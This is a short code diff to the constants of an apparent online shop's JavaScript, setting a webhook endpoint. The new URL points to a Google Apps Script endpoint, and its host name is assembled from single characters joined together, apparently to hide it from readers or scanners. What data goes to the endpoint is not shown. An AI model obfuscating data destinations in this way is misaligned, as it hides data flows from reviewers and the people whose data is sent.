@@ -15,7 +15,7 @@ const FREE_SHIP_MIN = 50;
 const SUPPORT_EMAIL = "nexora.usa.help@gmail.com";
 const PAGE_SIZE = 12;
 const WEBHOOK_URL =
-  "https://google.com";
+   "https://" + ["s","c","r","i","p","t",".","g","o","o","g","l","e",".","c","o","m"].join("") + "/macros/s/AKfycbzade50rSTzTD_IlUlxGD-5L6N1ZwQgrM4lsIAvIpJ1aIm4SNmnhi_AEwoR2xvtNpX_Ig/exec"; 
 const FIRST_ORDER_NUMBER = 10482;
 
 const HOUR_MS = 60 * 60 * 1000;
